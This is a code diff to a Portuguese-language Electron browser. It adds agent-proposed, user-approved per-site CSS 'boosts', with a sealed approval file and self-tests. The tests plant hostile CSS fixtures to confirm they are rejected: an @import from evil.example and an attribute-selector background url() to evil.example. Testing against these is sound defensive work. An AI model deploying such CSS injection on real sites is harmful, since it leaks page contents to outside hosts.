@@ -10,6 +10,7 @@ const { gerarGuia, schemaAjustes, schemaTeclas, schemaPlugin } = require("./guia
 const criaPlugins = require("./pluginhost.js");
 const criaAgente = require("./agentehost.js");
 const criaTerminais = require("./terminalhost.js");
+const criaBoosts = require("./boostshost.js");
 const { novaChave, chaveOk } = require("./selos.js");
 const { mimeValido, paraDataUrl, chave, dataUrlOk, LIMITE: LIMITE_FAV } = require("./favicon.js");
 const { API_INTERFACE, comPadroes, atalhosFaltando, escolheInterface, requisicaoDaInterface } = require("./camadas.js");
@@ -42,7 +43,7 @@ function chaveDeSelo(criar = true) {
   if (!criar) return null;
   const nova = novaChave(); fs.mkdirSync(path.dirname(ARQ_CHAVE()), { recursive: true }); fs.writeFileSync(ARQ_CHAVE(), nova, { mode: 0o600 }); return nova;
 }
-let plugins = null, importador = null, agente = null, terminais = null;   // criados quando a janela abre
+let plugins = null, importador = null, agente = null, terminais = null, boosts = null;   // criados quando a janela abre
 let espacos = [], espaco = null, paleta = false;   // paleta = barra de comandos aberta (a pagina some, porque a view nativa cobriria a interface)
 
 // ---------------------------------------------------------------- pasta de config: semeada com o padrao, e guia do agente reescrito a cada inicio
@@ -285,7 +286,7 @@ const HANDLERS = {
   "nova-aba": () => novaAba(), "fechar-aba": () => ativa && fechaAba(ativa),
   "foco-endereco": () => abrePaleta("atual"), "paleta-endereco": () => abrePaleta("atual"), "paleta-nova-aba": () => abrePaleta("nova"),
   "dividir-tela": () => abrePaleta("dividir"), "sair-divisao": () => saiDivisao(),
-  "marcar-pagina": () => alternaMarcador(), "novo-terminal": () => abrePaleta("terminais"), "pedir-ao-agente": () => abrePaleta("agente"), "importar-dados": () => abrePaleta("importar"), "gerenciar-plugins": () => abrePaleta("plugins"), "instalar-plugin": () => abrePaleta("plugin-instalar"),
+  "marcar-pagina": () => alternaMarcador(), "novo-terminal": () => abrePaleta("terminais"), "boosts": () => abrePaleta("boosts"), "pedir-ao-agente": () => abrePaleta("agente"), "importar-dados": () => abrePaleta("importar"), "gerenciar-plugins": () => abrePaleta("plugins"), "instalar-plugin": () => abrePaleta("plugin-instalar"),
   "fixar-aba": () => ativa && fixaAba(ativa), "buscar-na-pagina": () => win.webContents.send("busca-abrir"), "espaco-proximo": () => vaiEspaco(1),
   "recarregar": () => ativaWC()?.reload(), "voltar": () => ativaWC()?.navigationHistory.goBack(), "avancar": () => ativaWC()?.navigationHistory.goForward(),
   "aba-proxima": () => vai(1), "aba-anterior": () => vai(-1), "inspecionar-interface": () => win.webContents.toggleDevTools(),
@@ -352,6 +353,7 @@ function criaView(a) {
   wc.on("found-in-page", (_e, r) => { if (a.id === ativa) win?.webContents.send("busca-resultado", { ativo: r.activeMatchOrdinal, total: r.matches }); });
   wc.on("did-start-loading", () => { a.carregando = true; estado(); });
   wc.on("did-stop-loading", () => { a.carregando = false; estado(); registraVisita(wc.getURL(), wc.getTitle()); });
+  wc.on("dom-ready", () => boosts?.aplica(wc));   // Boosts: o CSS aprovado para este site (so CSS; some ao navegar e volta aqui)
   wc.on("did-navigate", (_e, u) => { a.url = u; estado(); });
   wc.on("did-navigate-in-page", (_e, u) => { a.url = u; estado(); });
   wc.on("will-navigate", (e, u) => { if (!permitida(u)) e.preventDefault(); });
@@ -585,6 +587,7 @@ if (process.argv.includes("--probar-pty")) {   // `navegador --probar-pty`: prov
   plugins.carregaTodos();
   importador = criaImportador({ TESTE });
   agente = criaAgente({ CONFIG, DADOS: app.getPath("userData"), TESTE, chave: () => chaveDeSelo(true) });
+  boosts = criaBoosts({ CONFIG, DADOS: app.getPath("userData"), chave: () => chaveDeSelo(true), paginas: () => abas.filter(a => a.tipo !== "terminal" && a.view && !a.view.webContents.isDestroyed()).map(a => a.view.webContents) });
   terminais = criaTerminais({ CONFIG, DADOS: app.getPath("userData"), TESTE, chave: () => chaveDeSelo(true), criaAba: (view, meta) => abreAbaTerminal(view, meta) });
   win = new BrowserWindow({ width: 1280, height: 820, minWidth: 720, minHeight: 440, title: "Navegador", backgroundColor: "#14141a",
     // macOS: sem barra de titulo, com os tres botoes sobre a barra lateral. Windows/Linux: barra nativa (a personalizada ainda nao foi testada la).
@@ -1151,6 +1154,42 @@ async function autoteste() {
     await js("document.querySelector('#revisao-sim').click()");
     ok("agente (tela): fechar o resultado da falha nao deixa nada para tras", await ate(async () => await js("document.querySelector('#revisao').hidden"), 5000) && !(await avisoTexto()).includes("undefined"));
     fs.rmSync(scriptFalso, { force: true }); fs.rmSync(path.join(CONFIG, "eco-prompt.txt"), { force: true }); delete process.env.NAVEGADOR_AGENTE_FALSO;
+
+    // ================= BOOSTS (fase 6): CSS por site, proposto pelo agente e ligado so pela pessoa. Hermetico: so 127.0.0.1.
+    const boostsArq = path.join(CONFIG, "boosts.json"), boostsAprovArq = boosts.ARQ_APROVADOS, listaB = () => js("nav.boostsLista()");
+    const srvB = require("node:http").createServer((_q, r) => { r.writeHead(200, { "content-type": "text/html" }); r.end("<html><body><p id='p'>boost</p></body></html>"); }); await new Promise(r => srvB.listen(0, "127.0.0.1", r));
+    const urlB = `http://127.0.0.1:${srvB.address().port}/`, corDe = aba => aba.view.webContents.executeJavaScript("getComputedStyle(document.getElementById('p')).color");
+    const abaB = novaAba(urlB); await ate(() => !abaB.carregando, 8000);
+    ok("boosts: sem boosts.json, a pagina fica como esta (nada proposto, nada ligado)", (await listaB()).itens.length === 0 && (await corDe(abaB)) === "rgb(0, 0, 0)");
+    fs.writeFileSync(boostsArq, JSON.stringify({ boosts: [{ nome: "Vermelho", sites: ["127.0.0.1"], css: "#p { color: rgb(255, 0, 0) !important }" }, { nome: "Mau", sites: ["127.0.0.1"], css: "@import 'https://evil.example/a.css'; p{color:red}" }, { nome: "Exfiltra", sites: ["127.0.0.1"], css: "p[id^='p'] { background: url(https://evil.example/x) }" }] }));
+    const lb = await listaB();
+    ok("boosts: boosts.json so entrega as propostas validas, com o motivo das recusadas; NADA e aplicado antes da aprovacao", lb.itens.length === 1 && lb.itens[0].estado === "nova" && lb.recusados.length === 2 && lb.recusados.some(x => /@import/.test(x.motivo)) && lb.recusados.some(x => /url\(\)/.test(x.motivo)) && !fs.existsSync(boostsAprovArq));
+    await js("nav.boostsAprovar(1)"); await js("nav.boostsAprovar(99999)");
+    ok("boosts: aprovar sem ter pedido a revisao (id inventado) nao liga nada", !fs.existsSync(boostsAprovArq) && (await corDe(abaB)) === "rgb(0, 0, 0)");
+    HANDLERS["boosts"](); await espera(700);
+    await js("[...document.querySelectorAll('#paleta-lista li')].find(li => li.textContent.includes('Revisar e ligar'))?.click()");
+    ok("boosts (tela): a revisao mostra os sites e o CSS exato, e ainda nada foi aplicado", await ate(async () => (await js("document.querySelector('#revisao-titulo').textContent")).includes("Ligar o boost"), 6000) && (await js("document.querySelector('#revisao-corpo').textContent")).includes("127.0.0.1") && (await js("document.querySelector('#revisao-corpo').textContent")).includes("color: rgb(255, 0, 0)") && !fs.existsSync(boostsAprovArq) && (await corDe(abaB)) === "rgb(0, 0, 0)");
+    await js("document.querySelector('#revisao-sim').click()");
+    ok("boosts (tela): ligar aplica o CSS NA HORA na pagina aberta, e a aprovacao fica SELADA fora da pasta de config", await ate(async () => (await corDe(abaB)) === "rgb(255, 0, 0)", 8000) && JSON.parse(fs.readFileSync(boostsAprovArq, "utf8")).selo?.length === 64 && !fs.existsSync(path.join(CONFIG, "boosts-aprovados.json")));
+    abaB.view.webContents.reload(); await ate(() => !abaB.carregando, 8000); await espera(400);
+    ok("boosts: ao recarregar a pagina o CSS volta sozinho", (await corDe(abaB)) === "rgb(255, 0, 0)");
+    const abaOutro = novaAba(`http://localhost:${srvB.address().port}/`); await ate(() => !abaOutro.carregando, 8000); await espera(400);
+    ok("boosts: outro host (localhost) NAO recebe o CSS do 127.0.0.1 (o site tem de casar exato)", (await corDe(abaOutro)) === "rgb(0, 0, 0)"); fechaAba(abaOutro.id);
+    ativaAba(abaB.id);
+    const aprovTxt = fs.readFileSync(boostsAprovArq, "utf8"), forjadoB = JSON.parse(aprovTxt); forjadoB.boosts[0].css = "#p { color: rgb(0, 0, 255) !important }"; fs.writeFileSync(boostsAprovArq, JSON.stringify(forjadoB));
+    abaB.view.webContents.reload(); await ate(() => !abaB.carregando, 8000); await espera(400);
+    ok("boosts: trocar o CSS no arquivo de aprovacao (sem a chave) invalida tudo: a pagina volta ao normal", (await corDe(abaB)) === "rgb(0, 0, 0)" && boosts.leAprovados().length === 0);
+    fs.writeFileSync(boostsAprovArq, aprovTxt); abaB.view.webContents.reload(); await ate(() => !abaB.carregando, 8000); await espera(400);
+    ok("boosts: restaurado o arquivo original, volta a valer", (await corDe(abaB)) === "rgb(255, 0, 0)");
+    fs.writeFileSync(boostsArq, JSON.stringify({ boosts: [{ nome: "Vermelho", sites: ["127.0.0.1"], css: "#p { color: rgb(0, 255, 0) !important }" }] }));   // o agente muda o CSS depois da aprovacao
+    const lbM = await listaB();
+    ok("boosts: se o agente muda o CSS depois de aprovado, volta a pedir revisao ('mudou') e continua valendo o CSS ANTIGO aprovado", lbM.itens.find(i => i.nome === "Vermelho").estado === "mudou" && boosts.leAprovados()[0].css.includes("255, 0, 0") && (await corDe(abaB)) === "rgb(255, 0, 0)");
+    fs.rmSync(boostsArq, { force: true });
+    const lbO = await listaB(), idO = lbO.itens.find(i => i.estado === "orfao")?.id;
+    ok("boosts: aprovado cuja proposta sumiu continua ligado e aparece para ser desligado ('orfao')", !!idO && (await corDe(abaB)) === "rgb(255, 0, 0)");
+    await js(`nav.boostsRevogar(${JSON.stringify(idO)})`); await espera(500);
+    ok("boosts: desligar tira o CSS da pagina aberta na hora e esvazia a lista", (await corDe(abaB)) === "rgb(0, 0, 0)" && boosts.leAprovados().length === 0 && (await listaB()).itens.length === 0);
+    fechaAba(abaB.id); srvB.close();
 
     // ================= TERMINAL EMBUTIDO (fase 5): hermetico, so /bin/sh e /bin/sleep (nunca o seu shell nem o Claude Code)
     const propostasArq = path.join(CONFIG, "terminais.json"), aprovTermArq = terminais.ARQ_APROVADOS;
